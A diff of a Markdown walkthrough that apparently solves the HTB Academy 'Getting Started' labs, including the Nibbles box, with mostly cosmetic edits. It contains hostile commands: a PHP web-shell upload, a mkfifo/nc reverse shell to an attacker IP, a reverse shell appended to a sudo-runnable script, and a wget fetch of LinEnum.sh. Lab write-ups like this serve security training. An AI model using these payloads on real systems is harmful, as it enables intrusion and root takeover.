@@ -62,7 +62,7 @@ we will run the command
 `netcat <target-IP> <target-port>`
 
 ![Figure 1.1 — Lab execution and output verification (Page 1)](/assets/images/posts/htb-academy/getting-started/p001_01.jpg)
-*_Figure 1.1 — Lab execution and output verification (Page 1)_*
+*Figure 1.1 — Lab execution and output verification (Page 1)*
 
 
 ### Service Scanning
@@ -80,19 +80,23 @@ nmap <target-IP> -p 8080 -sV
 ```
 
 
-Question: Perform an Nmap scan of the target and identify the non-default
-port that the telnet service is running on.
-Answer: 2323
-Method: we will run full ports scan with '-p-':
+> **Lab Question**: Perform an Nmap scan of the target and identify the non-default port that the telnet service is running on.
+>
+> **Flag / Answer**: `2323`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will run full ports scan with '-p-':
 ```bash
 nmap <target-IP> -p-
 ```
 
 ![Figure 2.1 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/getting-started/p002_01.jpg)
-*_Figure 2.1 — Lab execution and output verification (Page 2)_*
+*Figure 2.1 — Lab execution and output verification (Page 2)*
 
 ![Figure 2.2 — Lab execution and output verification (Page 2)](/assets/images/posts/htb-academy/getting-started/p002_02.jpg)
-*_Figure 2.2 — Lab execution and output verification (Page 2)_*
+*Figure 2.2 — Lab execution and output verification (Page 2)*
 
 
 > **Lab Question (Page 3)**: List the SMB shares available on the target host. Connect to the available share as the bob user. Once connected, access the folder called 'flag' and submit the contents of the flag.txt file
@@ -111,10 +115,10 @@ smbclient -L //10.129.152.52 -U "bob"
 we enter the password:
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/getting-started/p003_01.jpg)
-*_Figure 3.1 — Lab execution and output verification (Page 3)_*
+*Figure 3.1 — Lab execution and output verification (Page 3)*
 
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/getting-started/p003_02.jpg)
-*_Figure 3.2 — Lab execution and output verification (Page 3)_*
+*Figure 3.2 — Lab execution and output verification (Page 3)*
 
 
 Method 2: we can use crackmapexec to get a hold of NetBIOS name of the
@@ -138,19 +142,19 @@ crackmapexec smb <target-IP> --shares -u bob -p Welcome1 -d
 
 Personally I prefer the crackmapexec as it directly shows the permissions to the
 shares, and is sorted better.
-Either way we have access to the share 'users', lets enter it:
+Either way we have access to the share 'users', let's enter it:
 ```bash
 smbclient -U bob \\\\<target-IP>\\users
 ```
 
 ![Figure 4.1 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/getting-started/p004_01.jpg)
-*_Figure 4.1 — Lab execution and output verification (Page 4)_*
+*Figure 4.1 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/getting-started/p004_02.jpg)
-*_Figure 4.2 — Lab execution and output verification (Page 4)_*
+*Figure 4.2 — Lab execution and output verification (Page 4)*
 
 ![Figure 4.3 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/getting-started/p004_03.jpg)
-*_Figure 4.3 — Lab execution and output verification (Page 4)_*
+*Figure 4.3 — Lab execution and output verification (Page 4)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -161,16 +165,16 @@ cat flag.txt
 ```
 
 ![Figure 5.1 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/getting-started/p005_01.jpg)
-*_Figure 5.1 — Lab execution and output verification (Page 5)_*
+*Figure 5.1 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.2 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/getting-started/p005_02.jpg)
-*_Figure 5.2 — Lab execution and output verification (Page 5)_*
+*Figure 5.2 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/getting-started/p005_03.jpg)
-*_Figure 5.3 — Lab execution and output verification (Page 5)_*
+*Figure 5.3 — Lab execution and output verification (Page 5)*
 
 ![Figure 5.4 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/getting-started/p005_04.jpg)
-*_Figure 5.4 — Lab execution and output verification (Page 5)_*
+*Figure 5.4 — Lab execution and output verification (Page 5)*
 
 
 ### Web Enumeration
@@ -182,64 +186,63 @@ cat flag.txt
 
 #### Technical Methodology & Exploit Execution:
 
-first lets access the target web-server in the browser:
+first let's access the target web-server in the browser:
 `http://<target-IP>:<target-port>`
 
 
 We get to this nice looking website.
 
-It may contain hidden pages – lets use gobuster to check this out. We will use
+It may contain hidden pages – let's use gobuster to check this out. We will use
 the wordlist 'common.txt', pre-installed in the pwnbox in
 '/usr/share/seclists/Discovery/Web-Content/common.txt':
 ```bash
-gobuster dir -u http://<target-IP>:<target-port>/ -w
-/usr/share/seclists/Discovery/Web-Content/common.txt
+gobuster dir -u http://<target-IP>:<target-port>/ -w /usr/share/seclists/Discovery/Web-Content/common.txt
 ```
 
 ![Figure 6.1 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/getting-started/p006_01.jpg)
-*_Figure 6.1 — Lab execution and output verification (Page 6)_*
+*Figure 6.1 — Lab execution and output verification (Page 6)*
 
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/getting-started/p006_02.png)
-*_Figure 6.2 — Lab execution and output verification (Page 6)_*
+*Figure 6.2 — Lab execution and output verification (Page 6)*
 
 
 The scan found several possible pages, the relevant for us is 'robots.txt' (a
-instruction guide for web-crawlers). Lets enter it:
+instruction guide for web-crawlers). Let's enter it:
 `http://<target-IP>:<target-port>/robots.txt`
 
 
 The robots.txt blocks crawlers entry to the page /admin-login-page.php (which
-was not found in the scan). Lets go to it:
+was not found in the scan). Let's go to it:
 `http://<target-IP>:<target-port>/admin-login-page.php`
 
 
 It is a login panel to admin user.
-Lets inspect the page source to see if there is anything interesting:
+Let's inspect the page source to see if there is anything interesting:
 
 ![Figure 7.1 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/getting-started/p007_01.jpg)
-*_Figure 7.1 — Lab execution and output verification (Page 7)_*
+*Figure 7.1 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.2 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/getting-started/p007_02.jpg)
-*_Figure 7.2 — Lab execution and output verification (Page 7)_*
+*Figure 7.2 — Lab execution and output verification (Page 7)*
 
 ![Figure 7.3 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/getting-started/p007_03.jpg)
-*_Figure 7.3 — Lab execution and output verification (Page 7)_*
+*Figure 7.3 — Lab execution and output verification (Page 7)*
 
 
 →
 
 Very quickly we can observer this cute little comment where they were king
 enough to leave for us.
-Lets login using the found 'admin:password123' credentials:
+Let's login using the found 'admin:password123' credentials:
 
 ![Figure 8.1 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/getting-started/p008_01.png)
-*_Figure 8.1 — Lab execution and output verification (Page 8)_*
+*Figure 8.1 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/getting-started/p008_02.jpg)
-*_Figure 8.2 — Lab execution and output verification (Page 8)_*
+*Figure 8.2 — Lab execution and output verification (Page 8)*
 
 ![Figure 8.3 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/getting-started/p008_03.jpg)
-*_Figure 8.3 — Lab execution and output verification (Page 8)_*
+*Figure 8.3 — Lab execution and output verification (Page 8)*
 
 
 ### Public Exploits
@@ -251,21 +254,21 @@ Lets login using the found 'admin:password123' credentials:
 
 #### Technical Methodology & Exploit Execution:
 
-lets access the target web-server in the browser:
+let's access the target web-server in the browser:
 `http://<target-IP>:<target-port>`
 
 
 We get to this page where they tell us that the server is using 'Simple Backup
 Plugin' – version 2.7.10.
-Lets make a quick google search on that plugin for exploit:
+Let's make a quick google search on that plugin for exploit:
 
-We get to this path traversal exploit – lets enter it:
+We get to this path traversal exploit – let's enter it:
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/getting-started/p009_01.png)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/getting-started/p009_02.jpg)
-*_Figure 9.2 — Lab execution and output verification (Page 9)_*
+*Figure 9.2 — Lab execution and output verification (Page 9)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -277,16 +280,16 @@ python exploit.py http://<target-IP>:<target-port> /flag.txt
 where the parameters are:
 
 
-Lets see the results:
+Let's see the results:
 
 ![Figure 10.1 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/getting-started/p010_01.jpg)
-*_Figure 10.1 — Lab execution and output verification (Page 10)_*
+*Figure 10.1 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/getting-started/p010_02.jpg)
-*_Figure 10.2 — Lab execution and output verification (Page 10)_*
+*Figure 10.2 — Lab execution and output verification (Page 10)*
 
 ![Figure 10.3 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/getting-started/p010_03.jpg)
-*_Figure 10.3 — Lab execution and output verification (Page 10)_*
+*Figure 10.3 — Lab execution and output verification (Page 10)*
 
 
 ### Privilege Escalation
@@ -298,7 +301,7 @@ Lets see the results:
 
 #### Technical Methodology & Exploit Execution:
 
-first, lets ssh login to the target machine, using the target port – with
+first, let's ssh login to the target machine, using the target port – with
 the provided credentials 'user1:password1'
 ```bash
 ssh user1@<target-IP> -p <target-port>
@@ -309,20 +312,20 @@ ssh user1@<target-IP> -p <target-port>
 *
 
 We are in.
-Inside 'user'1, lets run
+Inside 'user'1, let's run
 ```bash
 sudo -l
 ```
 to see what commands can we run as sudo:
 
 ![Figure 11.1 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/getting-started/p011_01.jpg)
-*_Figure 11.1 — Lab execution and output verification (Page 11)_*
+*Figure 11.1 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/getting-started/p011_02.jpg)
-*_Figure 11.2 — Lab execution and output verification (Page 11)_*
+*Figure 11.2 — Lab execution and output verification (Page 11)*
 
 ![Figure 11.3 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/getting-started/p011_03.jpg)
-*_Figure 11.3 — Lab execution and output verification (Page 11)_*
+*Figure 11.3 — Lab execution and output verification (Page 11)*
 
 
 > **Lab Question (Page 12)**: Once you gain access to 'user2', try to find a way to escalate your privileges to root, to get the flag in '/root/flag.txt'.
@@ -332,7 +335,7 @@ to see what commands can we run as sudo:
 
 #### Technical Methodology & Exploit Execution:
 
-in user2 – lets run system wide search for any rogue ssh private keys
+in user2 – let's run system wide search for any rogue ssh private keys
 that might be lurking our there:
 ```bash
 find / -type f -name id_rsa 2>/dev/null
@@ -345,34 +348,34 @@ cat /root/.ssh/id_rsa
 ```
 
 
-We can. Lets use that to ssh login to root.
+We can. Let's use that to ssh login to root.
 
-Lets copy the key's content, and paste it in a file called 'id_rsa' in our pwnbox.
+Let's copy the key's content, and paste it in a file called 'id_rsa' in our pwnbox.
 It can be done with either nano editor (or vim), or with:
 ```bash
 echo '<key-content>' > id_rsa
 ```
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/getting-started/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/getting-started/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.3 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/getting-started/p012_03.jpg)
-*_Figure 12.3 — Lab execution and output verification (Page 12)_*
+*Figure 12.3 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.4 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/getting-started/p012_04.jpg)
-*_Figure 12.4 — Lab execution and output verification (Page 12)_*
+*Figure 12.4 — Lab execution and output verification (Page 12)*
 
 
-either way once the key is ready in the pwnbox, lets set its permission to 600
+either way once the key is ready in the pwnbox, let's set its permission to 600
 (only owner can read it):
 ```bash
 chmod 600 id_rsa
 ```
 
-when the permission is set – lets ssh login to root with the private key:
+when the permission is set – let's ssh login to root with the private key:
 ```bash
 ssh -i id_rsa root@<target-IP> -p <target-port>
 ```
@@ -385,10 +388,10 @@ As we can see in the screenshot – we immediately get the flag with the root
 shell.
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/getting-started/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/getting-started/p013_02.jpg)
-*_Figure 13.2 — Lab execution and output verification (Page 13)_*
+*Figure 13.2 — Lab execution and output verification (Page 13)*
 
 
 ### Nibbles - Enumeration
@@ -409,7 +412,7 @@ nmap <target-IP> -sV
 We can see that there is Apache web-server version 2.4.18 running on port 80
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/getting-started/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 
 ### Nibbles - Initial Foothold
@@ -421,60 +424,59 @@ We can see that there is Apache web-server version 2.4.18 running on port 80
 
 #### Technical Methodology & Exploit Execution:
 
-lets go in the browser to that apache-based website:
+let's go in the browser to that apache-based website:
 `http://<target-IP>`
 
 
-'Hello world!' , cute enough. Lets check the source code:
+'Hello world!' , cute enough. Let's check the source code:
 
 
 Line 16 – '/nibbleblog/' – if they say there is nothing interesting there… well it
-is interesting. Lets investigate further:
+is interesting. Let's investigate further:
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/getting-started/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 ![Figure 15.2 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/getting-started/p015_02.jpg)
-*_Figure 15.2 — Lab execution and output verification (Page 15)_*
+*Figure 15.2 — Lab execution and output verification (Page 15)*
 
 
-This looks like some blog, lets check those categories on the right, the 'Music'
+This looks like some blog, let's check those categories on the right, the 'Music'
 one for example:
 
 Nothing on the content seems interesting (the same applies for the rest of the
 categories), but on the path we see send parameters to
 '/nibbleblog/index.php'.
-Lets use gobuster to enumerate that sub-path further:
+Let's use gobuster to enumerate that sub-path further:
 
 We will use the same wordlist 'common.txt' , which already establish is located
 in '/usr/share/seclists/Discovery/Web-Content/common.txt' , within the
 pwnbox:
 ```bash
-gobuster dir -u http://<target-IP>/nibbleblog -w
-/usr/share/seclists/Discovery/Web-Content/common.txt
+gobuster dir -u http://<target-IP>/nibbleblog -w /usr/share/seclists/Discovery/Web-Content/common.txt
 ```
 
 ![Figure 16.1 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/getting-started/p016_01.jpg)
-*_Figure 16.1 — Lab execution and output verification (Page 16)_*
+*Figure 16.1 — Lab execution and output verification (Page 16)*
 
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/getting-started/p016_02.png)
-*_Figure 16.2 — Lab execution and output verification (Page 16)_*
+*Figure 16.2 — Lab execution and output verification (Page 16)*
 
 
-There are several interesting looking pages. Lets start with the '/README':
+There are several interesting looking pages. Let's start with the '/README':
 `http://<target-IP>/nibbleblog/README`
 
 
 The Nibbleblog version is 4.0.3
 
 ![Figure 17.1 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/getting-started/p017_01.png)
-*_Figure 17.1 — Lab execution and output verification (Page 17)_*
+*Figure 17.1 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.2 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/getting-started/p017_02.jpg)
-*_Figure 17.2 — Lab execution and output verification (Page 17)_*
+*Figure 17.2 — Lab execution and output verification (Page 17)*
 
 ![Figure 17.3 — Lab execution and output verification (Page 17)](/assets/images/posts/htb-academy/getting-started/p017_03.jpg)
-*_Figure 17.3 — Lab execution and output verification (Page 17)_*
+*Figure 17.3 — Lab execution and output verification (Page 17)*
 
 
 There is also the '/nibbleblog/admin.php' path:
@@ -483,20 +485,20 @@ There is also the '/nibbleblog/admin.php' path:
 
 We need credentials, this time there aren't any in the source code.
 
-Lets move on to the '/content' found in the scan:
+Let's move on to the '/content' found in the scan:
 `http://<target-IP>/nibbleblog/content`
 
 
-Lets see the 'private/' folder:
+Let's see the 'private/' folder:
 
 ![Figure 18.1 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/getting-started/p018_01.jpg)
-*_Figure 18.1 — Lab execution and output verification (Page 18)_*
+*Figure 18.1 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/getting-started/p018_02.jpg)
-*_Figure 18.2 — Lab execution and output verification (Page 18)_*
+*Figure 18.2 — Lab execution and output verification (Page 18)*
 
 ![Figure 18.3 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/getting-started/p018_03.jpg)
-*_Figure 18.3 — Lab execution and output verification (Page 18)_*
+*Figure 18.3 — Lab execution and output verification (Page 18)*
 
 
 And to users.xml:
@@ -509,43 +511,42 @@ There are some keywords from the file which could be attempted as password,
 eventually – 'nibbles' does the job – 'admin:nibbles':
 
 ![Figure 19.1 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/getting-started/p019_01.jpg)
-*_Figure 19.1 — Lab execution and output verification (Page 19)_*
+*Figure 19.1 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/getting-started/p019_02.jpg)
-*_Figure 19.2 — Lab execution and output verification (Page 19)_*
+*Figure 19.2 — Lab execution and output verification (Page 19)*
 
 ![Figure 19.3 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/getting-started/p019_03.jpg)
-*_Figure 19.3 — Lab execution and output verification (Page 19)_*
+*Figure 19.3 — Lab execution and output verification (Page 19)*
 
 
-*before we login, lets take a quick look in '/private/plugins/my_image/':
+*before we login, let's take a quick look in '/private/plugins/my_image/':
 
 There are 2 files there – 'db.xml' and 'image.php'.
 
-Anyway lets login:
+Anyway let's login:
 
-Here is the admin panel. Lets go to Plugins:
+Here is the admin panel. Let's go to Plugins:
 
 Plugins can be abused to upload web shell
 Further down there is 'My Image' plugin:
 
 ![Figure 20.1 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/getting-started/p020_01.jpg)
-*_Figure 20.1 — Lab execution and output verification (Page 20)_*
+*Figure 20.1 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/getting-started/p020_02.jpg)
-*_Figure 20.2 — Lab execution and output verification (Page 20)_*
+*Figure 20.2 — Lab execution and output verification (Page 20)*
 
 ![Figure 20.3 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/getting-started/p020_03.jpg)
-*_Figure 20.3 — Lab execution and output verification (Page 20)_*
+*Figure 20.3 — Lab execution and output verification (Page 20)*
 
 
 →
 
 We can upload an image, or something that will be processed as image by the
-server… so lets prepare our 'image' to be uploaded:
+server… so let's prepare our 'image' to be uploaded:
 ```bash
-echo '<?php system ("rm /tmp/f;mkfifo /tmp/f;cat
-/tmp/f|/bin/sh -i 2>&1|nc <attacker-IP> 4444 >/tmp/f"); ?>'
+echo '<?php system ("rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc <attacker-IP> 4444 >/tmp/f"); ?>'
 > image.php
 ```
 the file name is 'image.php'  - same name as the 'image.php' found in
@@ -556,41 +557,41 @@ course in real environment there would be defenses on the image uploads, but
 it is 'testing environment'):
 
 ![Figure 21.1 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/getting-started/p021_01.jpg)
-*_Figure 21.1 — Lab execution and output verification (Page 21)_*
+*Figure 21.1 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.2 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/getting-started/p021_02.png)
-*_Figure 21.2 — Lab execution and output verification (Page 21)_*
+*Figure 21.2 — Lab execution and output verification (Page 21)*
 
 ![Figure 21.3 — Lab execution and output verification (Page 21)](/assets/images/posts/htb-academy/getting-started/p021_03.jpg)
-*_Figure 21.3 — Lab execution and output verification (Page 21)_*
+*Figure 21.3 — Lab execution and output verification (Page 21)*
 
 
 And save.
-Before we 'trigger' the reverse shell – lets open netcat listener first, on port
+Before we 'trigger' the reverse shell – let's open netcat listener first, on port
 4444:
 ```bash
 nc -lnvp 4444
 ```
 
 
-Now, lets trigger the shell by browsing (or curl) to the reverse shell page in
+Now, let's trigger the shell by browsing (or curl) to the reverse shell page in
 `http://<target-IP>/nibbleblog/content/private/plugins/my_image/image.php`
 
 
 And we have a shell!
-Lets make a quick search of this user.txt flag:
+Let's make a quick search of this user.txt flag:
 ```bash
 find / -type f -name user.txt 2>/dev/null
 ```
 
 ![Figure 22.1 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/getting-started/p022_01.jpg)
-*_Figure 22.1 — Lab execution and output verification (Page 22)_*
+*Figure 22.1 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.2 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/getting-started/p022_02.jpg)
-*_Figure 22.2 — Lab execution and output verification (Page 22)_*
+*Figure 22.2 — Lab execution and output verification (Page 22)*
 
 ![Figure 22.3 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/getting-started/p022_03.jpg)
-*_Figure 22.3 — Lab execution and output verification (Page 22)_*
+*Figure 22.3 — Lab execution and output verification (Page 22)*
 
 
 > **Lab Question (Page 23)**: Escalate privileges and submit the root.txt flag.
@@ -600,45 +601,51 @@ find / -type f -name user.txt 2>/dev/null
 
 #### Technical Methodology & Exploit Execution:
 
-first – lets set python 'tty' on our established shell:
+first – let's set python 'tty' on our established shell:
 For that we will first confirm python3 is indeed installed on the system:
 which python3
 
 
-And once it confirmed it is installed – lets set the superior tty:
+And once it confirmed it is installed – let's set the superior tty:
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 ```
 
 
-Lets change our directory to '/home/nibbler' and investigate:
+Let's change our directory to '/home/nibbler' and investigate:
 ```bash
 cd /home/nibbler
 ```
+
+```bash
 ls
+```
 
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/getting-started/p023_01.jpg)
-*_Figure 23.1 — Lab execution and output verification (Page 23)_*
+*Figure 23.1 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.2 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/getting-started/p023_02.jpg)
-*_Figure 23.2 — Lab execution and output verification (Page 23)_*
+*Figure 23.2 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.3 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/getting-started/p023_03.png)
-*_Figure 23.3 — Lab execution and output verification (Page 23)_*
+*Figure 23.3 — Lab execution and output verification (Page 23)*
 
 ![Figure 23.4 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/getting-started/p023_04.jpg)
-*_Figure 23.4 — Lab execution and output verification (Page 23)_*
+*Figure 23.4 — Lab execution and output verification (Page 23)*
 
 
-mmm.. personal.zip. lets extract:
+mmm.. personal.zip. let's extract:
 ```bash
 cd /home/nibbler
 ```
+
+```bash
 ls
+```
 
 
 There is this 'personal/stuff/monitor .sh'
-Lets see what's in it:
+Let's see what's in it:
 ```bash
 cat personal/stuff/monitor.sh
 ```
@@ -649,13 +656,13 @@ looking at parts of it:
 It seems to run some system stuff.
 
 ![Figure 24.1 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/getting-started/p024_01.jpg)
-*_Figure 24.1 — Lab execution and output verification (Page 24)_*
+*Figure 24.1 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/getting-started/p024_02.jpg)
-*_Figure 24.2 — Lab execution and output verification (Page 24)_*
+*Figure 24.2 — Lab execution and output verification (Page 24)*
 
 ![Figure 24.3 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/getting-started/p024_03.jpg)
-*_Figure 24.3 — Lab execution and output verification (Page 24)_*
+*Figure 24.3 — Lab execution and output verification (Page 24)*
 
 
 Maybe we can use this to gain privilege escalation. 'LinEnum.sh' can help us
@@ -671,23 +678,23 @@ wget http://<attacker-IP>:8080/LinEnum.sh
 ```
 
 
-The file is sucsessfully downloaded. Lets grant it execution permissions and run
+The file is successfully downloaded. Let's grant it execution permissions and run
 it:
 ```bash
 chmod u+x LinEnum.sh
-```
 ./LinEnum.sh
+```
 
 ![Figure 25.1 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/getting-started/p025_01.jpg)
-*_Figure 25.1 — Lab execution and output verification (Page 25)_*
+*Figure 25.1 — Lab execution and output verification (Page 25)*
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/getting-started/p025_02.jpg)
-*_Figure 25.2 — Lab execution and output verification (Page 25)_*
+*Figure 25.2 — Lab execution and output verification (Page 25)*
 
 
 Somewhere within the output we will find this:
 
-It means we can run the 'monitor .sh' with sudo permissions. Lets see if we can
+It means we can run the 'monitor .sh' with sudo permissions. Let's see if we can
 write to it:
 ```bash
 ls -l personal/stuff/monitor.sh
@@ -696,7 +703,7 @@ ls -l personal/stuff/monitor.sh
 
 We do.
 
-Lets modify the file to get us reverse shell to port 4445:
+Let's modify the file to get us reverse shell to port 4445:
 ```bash
 echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc
 `<attacker-IP>` 4445 >/tmp/f' >> personal/stuff/monitor.sh
@@ -704,38 +711,38 @@ echo 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc
 *remember – '>>' is append to file. *
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/getting-started/p026_01.jpg)
-*_Figure 26.1 — Lab execution and output verification (Page 26)_*
+*Figure 26.1 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.2 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/getting-started/p026_02.jpg)
-*_Figure 26.2 — Lab execution and output verification (Page 26)_*
+*Figure 26.2 — Lab execution and output verification (Page 26)*
 
 ![Figure 26.3 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/getting-started/p026_03.jpg)
-*_Figure 26.3 — Lab execution and output verification (Page 26)_*
+*Figure 26.3 — Lab execution and output verification (Page 26)*
 
 
-Lets set a second netcat listener on the pwnbox, on port 4445:
+Let's set a second netcat listener on the pwnbox, on port 4445:
 ```bash
 nc -lnvp 4445
 ```
 
 
-Now lets sudo run the monitor .sh:
+Now let's sudo run the monitor .sh:
 ```bash
 sudo ./personal/stuff/monitor.sh
 ```
 
 
 We have a root shell! (which can be inferred from the '#').
-Lets go to the root directory, and get the flag:
+Let's go to the root directory, and get the flag:
 
 ![Figure 27.1 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/getting-started/p027_01.jpg)
-*_Figure 27.1 — Lab execution and output verification (Page 27)_*
+*Figure 27.1 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.2 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/getting-started/p027_02.jpg)
-*_Figure 27.2 — Lab execution and output verification (Page 27)_*
+*Figure 27.2 — Lab execution and output verification (Page 27)*
 
 ![Figure 27.3 — Lab execution and output verification (Page 27)](/assets/images/posts/htb-academy/getting-started/p027_03.jpg)
-*_Figure 27.3 — Lab execution and output verification (Page 27)_*
+*Figure 27.3 — Lab execution and output verification (Page 27)*
 
 
 ### Knowledge Check
@@ -747,13 +754,13 @@ Lets go to the root directory, and get the flag:
 
 #### Technical Methodology & Exploit Execution:
 
-lets begin with nmap the target machine using nmap, on all ports:
+let's begin with nmap the target machine using nmap, on all ports:
 ```bash
 nmap <target-IP> -p-
 ```
 
 
-Lets investigate the website further:
+Let's investigate the website further:
 ```bash
 nmap <target-IP> -p 80 -sV
 ```
@@ -762,24 +769,23 @@ nmap <target-IP> -p 80 -sV
 it runs on Apache, version 2.4.41.
 
 ![Figure 28.1 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/getting-started/p028_01.jpg)
-*_Figure 28.1 — Lab execution and output verification (Page 28)_*
+*Figure 28.1 — Lab execution and output verification (Page 28)*
 
 ![Figure 28.2 — Lab execution and output verification (Page 28)](/assets/images/posts/htb-academy/getting-started/p028_02.jpg)
-*_Figure 28.2 — Lab execution and output verification (Page 28)_*
+*Figure 28.2 — Lab execution and output verification (Page 28)*
 
 
-now that we know that – lets enter the webstie see what we are dealing with:
+now that we know that – let's enter the website see what we are dealing with:
 `http://<target-IP>`
 
 
 The website is using the CMS (content management service) 'GetSimple' .
 Maybe when we get our hands on its version, it might contain some exploit.
 
-Lets process by investigating hidden pages with gobuster, we will use the usual
+Let's process by investigating hidden pages with gobuster, we will use the usual
 'common.txt' wordlist used throughout the module:
 ```bash
-gobuster dir -u http://<target-IP> -w
-/usr/share/seclists/Discovery/Web-Content/common.txt
+gobuster dir -u http://<target-IP> -w /usr/share/seclists/Discovery/Web-Content/common.txt
 ```
 
